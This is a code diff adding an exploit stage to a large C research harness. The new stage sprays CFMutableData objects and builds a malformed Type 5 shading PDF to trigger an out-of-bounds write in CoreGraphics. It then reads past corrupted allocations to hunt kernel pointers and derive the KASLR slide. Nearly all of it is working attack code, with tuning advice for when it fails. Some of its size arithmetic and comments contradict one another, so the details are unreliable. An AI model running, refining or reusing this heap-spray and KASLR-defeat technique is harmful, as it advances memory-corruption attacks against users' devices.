@@ -36695,6 +36695,317 @@ static void r544_sptm_toctou_combo(void) {
  * Race rounds that might trigger SIGBUS are excluded.
  * =================================================================== */
 
+/* ===================================================================
+ * Round 545: OOB Read-Back KASLR Probe
+ *
+ * Uses CVE-2026-112611 (Type 5 OOB write) to corrupt the length field
+ * of an adjacent heap CFMutableData allocation. After rendering, the
+ * CFData reports a larger length than allocated, letting us read past
+ * its boundary into neighboring heap allocations. Those neighbors may
+ * contain kernel pointers (from IOKit, IOSurface properties, etc.)
+ * that reveal the KASLR slide.
+ *
+ * Strategy:
+ * 1. Spray CFMutableData objects of a specific kalloc bucket size
+ * 2. Free alternating objects to create holes
+ * 3. Render a Type 5 PDF whose OOB overflow lands in a CFData header
+ * 4. Walk the spray checking which CFData grew in length
+ * 5. Read the extended portion for kernel pointer range values
+ *
+ * The overflow writes color component doubles (8 bytes each). By
+ * controlling how many extra outputs the Function produces, we control
+ * the overflow length. A small overflow (e.g., 6 extra outputs = 48 bytes)
+ * is enough to corrupt the CFData length field without destabilizing the
+ * process.
+ *
+ * Key insight: CFMutableData stores its length at a fixed offset in its
+ * internal storage. If we overflow into that field with a larger value,
+ * subsequent CFDataGetLength/CFDataGetBytePtr calls will expose memory
+ * past the allocation boundary.
+ * =================================================================== */
+
+static void r545_oob_readback_kaslr(void) {
+    rlog("=== Round 545: OOB Read-Back KASLR Probe ===\n");
+    rlog("Goal: Use CVE-2026-112611 overflow to corrupt adjacent CFData length,\n");
+    rlog("      then read past boundary to find kernel pointers in heap\n\n");
+
+    struct sigaction sa_new, sa_old_segv, sa_old_bus;
+    memset(&sa_new, 0, sizeof(sa_new));
+    sa_new.sa_sigaction = r508_sighandler;
+    sa_new.sa_flags = SA_SIGINFO;
+    sigemptyset(&sa_new.sa_mask);
+
+    /* Parameters tuned for kalloc.4096 bucket.
+     *
+     * Type 5 shading with VPR=16, ROWS=2, BitsPerComponent=8:
+     *   - CoreGraphics allocates color buffer = VPR * ROWS * sizeof(CGFloat) * N_cs_components
+     *   - For DeviceRGB (3 components): 16 * 2 * 8 * 3 = 768 bytes
+     *   - But Function outputs NOUT components: overflow = (NOUT - 3) * 8 bytes per vertex eval
+     *
+     * We want overflow to be small and controlled: just enough to corrupt
+     * the next allocation's metadata. Using NOUT=6 gives 3 extra outputs
+     * per vertex = 24 extra bytes written. With 32 vertices evaluated,
+     * total overflow could be much larger — but the draw loop evaluates
+     * the function once per unique color-space coordinate, so actual
+     * overflow depends on mesh complexity.
+     *
+     * For a minimal mesh (VPR=4, ROWS=2 = 8 vertices), the function is
+     * evaluated at each vertex: 8 evaluations × 3 extra outputs × 8 bytes = 192 bytes overflow.
+     * This is enough to reach into the next allocation header.
+     */
+
+    const int VPR = 4;
+    const int ROWS = 2;
+    const int NOUT = 6;
+    const int NVERT = VPR * ROWS;
+    const int N_CS = 3;  /* DeviceRGB */
+    int expected_buf = NVERT * sizeof(double) * N_CS; /* 8 * 8 * 3 = 192 */
+    int expected_overflow = NVERT * sizeof(double) * (NOUT - N_CS); /* 8 * 8 * 3 = 192 */
+
+    rlog("  VPR=%d ROWS=%d NOUT=%d NVERT=%d\n", VPR, ROWS, NOUT, NVERT);
+    rlog("  Expected color buffer: %d bytes\n", expected_buf);
+    rlog("  Expected overflow: ~%d bytes (may vary with draw loop)\n", expected_overflow);
+
+    /* Phase 1: Heap spray with CFMutableData objects.
+     * We spray objects sized to land in the same kalloc bucket as the
+     * shading color buffer. After spray, free alternating ones to create
+     * holes where CoreGraphics will allocate its buffer. */
+
+    #define R545_SPRAY_COUNT 256
+    #define R545_SPRAY_SIZE  192  /* Match expected color buffer size */
+    #define R545_SENTINEL    0xBB
+
+    CFMutableDataRef spray[R545_SPRAY_COUNT];
+    uint8_t fill_pattern[R545_SPRAY_SIZE];
+    memset(fill_pattern, R545_SENTINEL, sizeof(fill_pattern));
+
+    rlog("\n  Phase 1: Spraying %d CFMutableData objects (%d bytes each)...\n",
+         R545_SPRAY_COUNT, R545_SPRAY_SIZE);
+
+    for (int i = 0; i < R545_SPRAY_COUNT; i++) {
+        spray[i] = CFDataCreateMutable(kCFAllocatorDefault, 0);
+        CFDataAppendBytes(spray[i], fill_pattern, R545_SPRAY_SIZE);
+    }
+
+    /* Record original lengths */
+    CFIndex orig_lengths[R545_SPRAY_COUNT];
+    for (int i = 0; i < R545_SPRAY_COUNT; i++)
+        orig_lengths[i] = CFDataGetLength(spray[i]);
+
+    rlog("  Spray complete. All lengths = %ld\n", (long)orig_lengths[0]);
+
+    /* Phase 2: Free alternating objects to create holes */
+    rlog("  Phase 2: Freeing even-indexed objects to create holes...\n");
+    for (int i = 0; i < R545_SPRAY_COUNT; i += 2) {
+        CFRelease(spray[i]);
+        spray[i] = NULL;
+    }
+
+    /* Phase 3: Render Type 5 PDF with Function outputting NOUT components
+     * into DeviceRGB (3 components). The overflow should land in an
+     * adjacent CFMutableData object from our spray. */
+    rlog("  Phase 3: Rendering OOB Type 5 PDF (overflow into heap)...\n");
+
+    /* Build mesh stream: 8-bit coords, 8-bit single component */
+    uint8_t mesh[NVERT * 3];
+    for (int i = 0; i < NVERT; i++) {
+        mesh[i * 3 + 0] = (uint8_t)(10 + (i % VPR) * 50); /* x spread across page */
+        mesh[i * 3 + 1] = (uint8_t)(10 + (i / VPR) * 100); /* y = row */
+        mesh[i * 3 + 2] = (uint8_t)(i * 30);                /* color input */
+    }
+    int mesh_len = NVERT * 3;
+
+    /* Build C0/C1 arrays: 6 outputs, all small values */
+    char c_vals[256];
+    int cvl = 0;
+    for (int i = 0; i < NOUT; i++) {
+        if (i > 0) c_vals[cvl++] = ' ';
+        cvl += snprintf(c_vals + cvl, sizeof(c_vals) - (size_t)cvl, "0.%d", i + 1);
+    }
+    c_vals[cvl] = '\0';
+
+    char c1_vals[256];
+    int c1l = 0;
+    for (int i = 0; i < NOUT; i++) {
+        if (i > 0) c1_vals[c1l++] = ' ';
+        c1l += snprintf(c1_vals + c1l, sizeof(c1_vals) - (size_t)c1l, "0.%d", NOUT - i);
+    }
+    c1_vals[c1l] = '\0';
+
+    /* Build PDF */
+    size_t pdf_cap = 4096 + (size_t)mesh_len;
+    char *pdf = (char *)malloc(pdf_cap);
+    int pl = 0;
+
+    pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "%%PDF-1.7\n%%\xe2\xe3\xcf\xd3\n");
+    int o1 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "1 0 obj\n<< /Type /Catalog /Pages 2 0 R >>\nendobj\n");
+    int o2 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "2 0 obj\n<< /Type /Pages /Kids [3 0 R] /Count 1 >>\nendobj\n");
+    int o3 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "3 0 obj\n<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] "
+        "/Resources << /Shading << /Sh1 5 0 R >> >> /Contents 4 0 R >>\nendobj\n");
+    const char *content = " /Sh1 sh\n";
+    int o4 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "4 0 obj\n<< /Length %d >>\nstream\n%s\nendstream\nendobj\n",
+        (int)strlen(content), content);
+
+    /* Shading object: Type 5, DeviceRGB, with oversized Function */
+    int o5 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "5 0 obj\n<< /ShadingType 5 /ColorSpace /DeviceRGB "
+        "/BitsPerCoordinate 8 /BitsPerComponent 8 /VerticesPerRow %d "
+        "/Decode [0 200 0 200 0 1] /Function 6 0 R /Length %d >>\nstream\n",
+        VPR, mesh_len);
+    memcpy(pdf + pl, mesh, (size_t)mesh_len); pl += mesh_len;
+    pl += snprintf(pdf + pl, pdf_cap - (size_t)pl, "\nendstream\nendobj\n");
+
+    /* Function: Type 2, 1 input, NOUT outputs */
+    int o6 = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "6 0 obj\n<< /FunctionType 2 /Domain [0 1] /N 1 "
+        "/C0 [%s] /C1 [%s] >>\nendobj\n",
+        c_vals, c1_vals);
+
+    /* Cross-reference */
+    int xo = pl; pl += snprintf(pdf + pl, pdf_cap - (size_t)pl,
+        "xref\n0 7\n0000000000 65535 f \n"
+        "%010d 00000 n \n%010d 00000 n \n%010d 00000 n \n"
+        "%010d 00000 n \n%010d 00000 n \n%010d 00000 n \n"
+        "trailer\n<< /Size 7 /Root 1 0 R >>\nstartxref\n%d\n%%%%EOF\n",
+        o1, o2, o3, o4, o5, o6, xo);
+
+    rlog("  PDF: %d bytes, mesh: %d bytes\n", pl, mesh_len);
+
+    /* Render the PDF — this triggers the overflow */
+    r508_fault_caught = 0;
+    r508_fault_addr = 0;
+    sigaction(SIGSEGV, &sa_new, &sa_old_segv);
+    sigaction(SIGBUS, &sa_new, &sa_old_bus);
+
+    int render_ok = 0;
+    if (sigsetjmp(r508_jmpbuf, 1) == 0) {
+        CFDataRef pd = CFDataCreate(kCFAllocatorDefault,
+            (const UInt8 *)pdf, (CFIndex)pl);
+        CGDataProviderRef dp = CGDataProviderCreateWithCFData(pd);
+        CGPDFDocumentRef dc = CGPDFDocumentCreateWithProvider(dp);
+        if (dc) {
+            CGPDFPageRef pg = CGPDFDocumentGetPage(dc, 1);
+            if (pg) {
+                CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+                uint32_t *px = (uint32_t *)calloc(4 * 4, 4);
+                CGContextRef cx = CGBitmapContextCreate(px, 4, 4, 8, 4 * 4, cs,
+                    (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+                CGContextDrawPDFPage(cx, pg);
+                rlog("  Render: SURVIVED (no fault)\n");
+                render_ok = 1;
+                CGContextRelease(cx); CGColorSpaceRelease(cs); free(px);
+            } else {
+                rlog("  No page returned\n");
+            }
+            CGPDFDocumentRelease(dc);
+        } else {
+            rlog("  CGPDFDocumentCreateWithProvider returned NULL\n");
+        }
+        CGDataProviderRelease(dp); CFRelease(pd);
+    } else {
+        uint64_t far = r508_fault_addr;
+        rlog("  CRASH FAR=0x%016llx\n", (unsigned long long)far);
+        rlog("  Overflow triggered but faulted — heap layout needs tuning\n");
+    }
+
+    sigaction(SIGSEGV, &sa_old_segv, NULL);
+    sigaction(SIGBUS, &sa_old_bus, NULL);
+
+    /* Phase 4: Scan surviving spray objects for length corruption */
+    rlog("\n  Phase 4: Scanning spray for corrupted lengths...\n");
+    int corrupted = 0;
+    int kptr_hits = 0;
+
+    for (int i = 1; i < R545_SPRAY_COUNT; i += 2) {
+        if (!spray[i]) continue;
+        CFIndex cur_len = CFDataGetLength(spray[i]);
+        if (cur_len != orig_lengths[i]) {
+            rlog("  *** spray[%d] length changed: %ld -> %ld (delta=%ld) ***\n",
+                 i, (long)orig_lengths[i], (long)cur_len,
+                 (long)(cur_len - orig_lengths[i]));
+            corrupted++;
+
+            /* If length grew, read the extended portion for kernel pointers */
+            if (cur_len > orig_lengths[i] && cur_len < orig_lengths[i] + 4096) {
+                const UInt8 *bytes = CFDataGetBytePtr(spray[i]);
+                CFIndex extra_start = orig_lengths[i];
+                CFIndex extra_end = cur_len;
+
+                rlog("  Reading %ld extra bytes beyond original allocation:\n",
+                     (long)(extra_end - extra_start));
+
+                for (CFIndex off = extra_start; off + 8 <= extra_end; off += 8) {
+                    uint64_t qw;
+                    memcpy(&qw, bytes + off, 8);
+
+                    /* Check kernel pointer ranges:
+                     * arm64e: 0xFFFFFF8000000000 - 0xFFFFFFFBFFFFFFFF
+                     * With KASLR: typically 0xFFFFFFF007004000 + slide */
+                    if ((qw >> 40) == 0xFFFFFF || (qw >> 40) == 0xFFFFFE) {
+                        rlog("  +%04lx: 0x%016llx *** KERNEL POINTER ***\n",
+                             (long)(off - extra_start), (unsigned long long)qw);
+                        kptr_hits++;
+
+                        /* Strip PAC and check KASLR slide alignment */
+                        uint64_t stripped = qw | 0xFFFF000000000000ULL;
+                        uint64_t ktext_base = 0xFFFFFFF007004000ULL;
+                        if (stripped >= ktext_base &&
+                            stripped < ktext_base + 0x0000000100000000ULL) {
+                            uint64_t slide = (stripped - ktext_base) & ~0x1FFFFFULL;
+                            if (slide < 0x4000000ULL) {
+                                rlog("  *** POSSIBLE KASLR SLIDE: 0x%llx ***\n",
+                                     (unsigned long long)slide);
+                                rlog("  *** Kernel base = 0x%llx ***\n",
+                                     (unsigned long long)(ktext_base + slide));
+                            }
+                        }
+                    } else if (qw != 0 && qw != 0xBBBBBBBBBBBBBBBBULL) {
+                        /* Log interesting non-sentinel values */
+                        if ((off - extra_start) < 128) {
+                            rlog("  +%04lx: 0x%016llx\n",
+                                 (long)(off - extra_start), (unsigned long long)qw);
+                        }
+                    }
+                }
+            }
+        }
+    }
+
+    rlog("\n  Results:\n");
+    rlog("  Render: %s\n", render_ok ? "survived" : "crashed");
+    rlog("  Corrupted spray objects: %d / %d\n", corrupted, R545_SPRAY_COUNT / 2);
+    rlog("  Kernel pointers found: %d\n", kptr_hits);
+
+    if (kptr_hits > 0) {
+        rlog("  *** OOB READ-BACK KASLR BYPASS WORKING ***\n");
+        rlog("  *** This is a self-contained KASLR defeat using the PDF bug ***\n");
+    } else if (corrupted > 0) {
+        rlog("  Overflow reached adjacent allocations but no kptrs in range\n");
+        rlog("  Try: increase spray count, vary timing, spray IOKit objects nearby\n");
+    } else if (render_ok) {
+        rlog("  No corruption detected — overflow may target different bucket\n");
+        rlog("  Try: adjust VPR/ROWS to change color buffer size\n");
+        rlog("  Or: overflow is absorbed by padding between allocations\n");
+    } else {
+        rlog("  Render crashed — overflow destabilized allocator\n");
+        rlog("  Try: reduce NOUT for smaller overflow, or use different heap bucket\n");
+    }
+
+    /* Cleanup */
+    for (int i = 0; i < R545_SPRAY_COUNT; i++) {
+        if (spray[i]) CFRelease(spray[i]);
+    }
+    free(pdf);
+
+    rlog("\n=== Round 545 complete ===\n");
+    fflush(stdout);
+}
+
 static void r999_diagnostic_suite(void) {
     rlog("=== Round 999: Full Diagnostic Suite ===\n");
     rlog("Running all safe diagnostic rounds in optimal order\n");
@@ -107873,6 +108184,12 @@ new_modes:
             rlog("*** rounds=999: Full diagnostic suite (all safe rounds) ***\n\n");
             fflush(stdout);
             r999_diagnostic_suite();
+            goto done;
+        }
+        if (rounds == 545) {
+            rlog("*** rounds=545: OOB read-back KASLR probe ***\n\n");
+            fflush(stdout);
+            r545_oob_readback_kaslr();
             goto done;
         }
         if (rounds == 544) {
